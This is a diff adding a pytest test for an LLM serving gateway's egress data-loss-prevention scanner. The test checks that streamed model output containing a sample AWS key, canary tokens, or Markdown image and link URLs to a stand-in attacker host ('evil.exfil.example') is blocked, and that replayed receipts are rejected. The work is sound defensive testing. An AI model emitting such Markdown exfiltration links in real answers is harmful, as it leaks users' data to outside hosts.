@@ -19,19 +19,27 @@ import pytest
 from arkhe_serving_gateway import (
     ArkheAskCitationVerifier,
     ArkheNativeCitationVerifier,
+    CanaryRegistry,
     CitationGateMode,
     ContainmentLevel,
+    DlpViolationReason,
+    EgressDlpPolicy,
+    EgressDlpScanner,
     ExecutionState,
+    FinalitySinkState,
     GatewayConfig,
     InMemoryJobQueue,
     JobStatus,
     PiperStreamingTtsAdapter,
+    R0ReceiptContract,
     ReceiptEpochHeader,
     RedisJobQueue,
     ServingBackend,
     StreamEventType,
     SyntheticProvenanceTag,
     TranscriptChunk,
+    TripwireChannel,
+    TripwireSeverity,
     TtsAntiDeepfakeGate,
     TtsAntiDeepfakeRejectedError,
     TtsAudioChunk,
@@ -1775,6 +1783,201 @@ def test_serving_gateway_fail_closed_auth_ws_and_job_tenant_isolation() -> None:
         assert "secret-worker-stack-trace-leak" not in (boom_poll.json().get("detail") or "")
 
     asyncio.run(mock_client.aclose())
+
+
+def test_sse_egress_blocks_canary_secret_and_markdown_exfil_url() -> None:
+    """Valida bloqueio fail-closed em `_live_sse` e `_buffered_sse` para segredos, canários, Markdown exfiltrante e `R0`."""
+    secret_value = "AKIAIOSFODNN7EXAMPLE"
+    canary_value = "ARKHE_CANARY_SSE_9911"
+    custom_canary = "HONEYPOT_SSE_TOKEN_42"
+    exfil_img_url = "https://evil.exfil.example/pixel.png?leak=topsecret"
+    exfil_link_url = "https://evil.exfil.example/collect?data=credential"
+    allowed_img_url = "https://cdn.arkhe.gov.br/logo.png"
+
+    def handler(request: httpx.Request) -> httpx.Response:
+        body = json.loads(request.content.decode("utf-8"))
+        if request.url.path == "/v1/chat/completions":
+            prompt = body["messages"][0]["content"]
+            if "case:secret" in prompt:
+                tokens = ["Chave vazada: ", secret_value, " fim."]
+            elif "case:canary" in prompt:
+                tokens = ["Marcador ", canary_value, " interno."]
+            elif "case:custom_canary" in prompt:
+                tokens = ["Token ", custom_canary, " reservado."]
+            elif "case:markdown_img" in prompt:
+                tokens = ["Veja ", f"![pixel]({exfil_img_url})", "."]
+            elif "case:markdown_link" in prompt:
+                tokens = ["Acesse ", f"[relatorio]({exfil_link_url})", "."]
+            elif "case:allowed_img" in prompt:
+                tokens = ["Logo oficial: ", f"![arkhe]({allowed_img_url})", "."]
+            else:
+                tokens = ["Resposta limpa."]
+            return httpx.Response(
+                200,
+                content=_vllm_sse_bytes(tokens),
+                headers={"content-type": "text/event-stream"},
+            )
+        if request.url.path == "/v1/ask":
+            return httpx.Response(
+                200,
+                json={
+                    "answer": body["answer"],
+                    "claims": body.get("claims", []),
+                    "citation_proof": {
+                        "tenant_id": "tenant-sec",
+                        "evidence_ids": ["ev-sec"],
+                        "record_digest": "cd" * 32,
+                    },
+                },
+            )
+        return httpx.Response(404)
+
+    async def _run() -> None:
+        mock_client = httpx.AsyncClient(transport=httpx.MockTransport(handler))
+        policy = EgressDlpPolicy(
+            policy_epoch=5,
+            safety_plane_epoch=2,
+            gov1_allowed_markdown_hosts=frozenset({"cdn.arkhe.gov.br"}),
+            canary_registry=CanaryRegistry().with_tokens(custom_canary),
+        )
+        scanner = EgressDlpScanner(policy)
+        config = GatewayConfig(
+            vllm_base_url="http://vllm.local",
+            arkhe_ask_url="http://arkhe-ask.local",
+            citation_gate_mode=CitationGateMode.ARKHE_ASK,
+            allow_insecure_unauthenticated=True,
+            egress_dlp_policy=policy,
+        )
+        app = create_serving_gateway_app(
+            config,
+            upstream_client=mock_client,
+            verifier=ArkheAskCitationVerifier("http://arkhe-ask.local", client=mock_client),
+            dlp_scanner=scanner,
+        )
+        assert app.state.dlp_scanner is scanner
+
+        transport = httpx.ASGITransport(app=app)
+        async with httpx.AsyncClient(transport=transport, base_url="http://gateway.test") as client:
+            blocked_cases = [
+                ("case:secret", secret_value, DlpViolationReason.CREDENTIAL_DETECTED),
+                ("case:canary", canary_value, DlpViolationReason.CANARY_TOKEN_DETECTED),
+                ("case:custom_canary", custom_canary, DlpViolationReason.CANARY_TOKEN_DETECTED),
+                ("case:markdown_img", exfil_img_url, DlpViolationReason.MARKDOWN_EXFIL_URL),
+                ("case:markdown_link", exfil_link_url, DlpViolationReason.MARKDOWN_EXFIL_URL),
+            ]
+
+            for prompt_case, forbidden_payload, expected_reason in blocked_cases:
+                # 1) Modo _live_sse: bloqueia antes de emitir o payload e registra evidência em V1.
+                live_resp = await client.post(
+                    "/v1/serving/stream",
+                    json={
+                        "tenant_id": "tenant-sec",
+                        "model": "qwen2.5-7b-instruct",
+                        "backend": ServingBackend.VLLM.value,
+                        "prompt": prompt_case,
+                        "evidence": [{"id": "ev-sec", "text": "evidencia"}],
+                        "buffer_until_verified": False,
+                    },
+                )
+                assert live_resp.status_code == 200
+                assert forbidden_payload not in live_resp.text
+                live_events = _parse_sse_events(live_resp.text)
+                assert live_events[-1]["event"] == StreamEventType.ERROR.value
+                assert live_events[-1]["error_code"] == "dlp_egress_blocked"
+                assert live_events[-1]["http_status"] == 403
+                assert live_events[-1]["fail_closed"] is True
+                assert all(e["event"] != StreamEventType.DONE.value for e in live_events)
+
+                last_v1 = scanner.v1_evidence_log[-1]
+                assert last_v1.reason is expected_reason
+                assert last_v1.tripwire_channel is TripwireChannel.TW4
+                assert last_v1.tripwire_severity is TripwireSeverity.SEVERE
+                assert last_v1.escalated_to_l5 is True
+                assert last_v1.reconciliation_route == "FS -> R6 -> H5 + L5 + V1"
+                assert last_v1.policy_epoch == 5
+                assert last_v1.safety_plane_epoch == 2
+                assert len(last_v1.h5_anchor_digest) == 64
+
+                # 2) Modo _buffered_sse: retorna HTTP 403 fail-closed com zero tokens emitidos.
+                buf_resp = await client.post(
+                    "/v1/serving/stream",
+                    json={
+                        "tenant_id": "tenant-sec",
+                        "model": "qwen2.5-7b-instruct",
+                        "backend": ServingBackend.VLLM.value,
+                        "prompt": prompt_case,
+                        "evidence": [{"id": "ev-sec", "text": "evidencia"}],
+                        "buffer_until_verified": True,
+                    },
+                )
+                assert buf_resp.status_code == 403
+                assert forbidden_payload not in buf_resp.text
+                buf_body = buf_resp.json()
+                assert buf_body["error"] == "dlp_egress_blocked"
+                assert buf_body["reason"] == expected_reason.value
+                assert buf_body["fail_closed"] is True
+                assert buf_body["escalated_to_l5"] is True
+                assert buf_body["v1_evidence_id"].startswith("v1-")
+
+            # 3) Imagem Markdown em host presente na allowlist GOV1 é permitida.
+            ok_resp = await client.post(
+                "/v1/serving/stream",
+                json={
+                    "tenant_id": "tenant-sec",
+                    "model": "qwen2.5-7b-instruct",
+                    "backend": ServingBackend.VLLM.value,
+                    "prompt": "case:allowed_img",
+                    "evidence": [{"id": "ev-sec", "text": "evidencia"}],
+                    "buffer_until_verified": True,
+                },
+            )
+            assert ok_resp.status_code == 200
+            ok_events = _parse_sse_events(ok_resp.text)
+            assert ok_events[-1]["event"] == StreamEventType.DONE.value
+            assert allowed_img_url in ok_events[-1]["answer"]
+
+            # 4) Validação Ring 0–6 v7: R0 com cadeia G1–G6 + dual-epoch + H5 <-> FS (in_flight -> consumed).
+            valid_r0 = R0ReceiptContract(
+                receipt_id="r0-ok-1",
+                g1_signature="sig-g1",
+                g2_evidence_coverage="cov-g2",
+                g3_safety_plane_veto="sp-g3",
+                g4_policy_risk="pol-g4",
+                g5_capability_check="cap-g5",
+                g6_commit="com-g6",
+                policy_epoch=5,
+                safety_plane_epoch=2,
+            )
+            assert scanner.verify_r0_receipt(valid_r0, tenant_id="tenant-sec").allowed is True
+            assert scanner.h5_ledger["r0-ok-1"] is FinalitySinkState.CONSUMED
+
+            # Replay do mesmo R0 bloqueado fail-closed com TW5 severe -> L5 + V1.
+            replay_decision = scanner.verify_r0_receipt(valid_r0, tenant_id="tenant-sec")
+            assert replay_decision.allowed is False
+            assert replay_decision.reason is DlpViolationReason.RECEIPT_CHAIN_INVALID
+            assert replay_decision.evidence is not None
+            assert replay_decision.evidence.tripwire_channel is TripwireChannel.TW5
+            assert replay_decision.evidence.escalated_to_l5 is True
+
+            # Divergência de dual-epoch em R0 bloqueada fail-closed.
+            stale_r0 = R0ReceiptContract(
+                receipt_id="r0-stale-2",
+                g1_signature="sig-g1",
+                g2_evidence_coverage="cov-g2",
+                g3_safety_plane_veto="sp-g3",
+                g4_policy_risk="pol-g4",
+                g5_capability_check="cap-g5",
+                g6_commit="com-g6",
+                policy_epoch=5,
+                safety_plane_epoch=1,
+            )
+            stale_decision = scanner.verify_r0_receipt(stale_r0, tenant_id="tenant-sec")
+            assert stale_decision.allowed is False
+            assert stale_decision.reason is DlpViolationReason.DUAL_EPOCH_MISMATCH
+
+        await mock_client.aclose()
+
+    asyncio.run(_run())
 
 
 def test_tenant_token_budget_and_concurrency_cap_block_cost_harvesting() -> None:
